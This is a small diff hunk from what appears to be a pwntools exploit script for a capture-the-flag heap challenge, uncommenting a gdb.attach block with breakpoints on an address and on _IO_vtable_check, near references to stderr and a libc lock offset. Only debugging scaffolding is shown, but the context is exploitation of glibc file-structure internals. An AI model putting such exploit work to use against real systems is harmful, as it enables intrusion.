@@ -69,11 +69,11 @@ write_book(p,(ptr_stderr - books_addr) // 8,[
 
 
 
-# gdb.attach(p,"""
-# source gg.py
-# b *0x0155555280EEF            
-# b *_IO_vtable_check
-# """)
+gdb.attach(p,"""
+source gg.py
+b *0x0155555280EEF            
+b *_IO_vtable_check
+""")
 
 
 lock = libc.address + 0x21a970
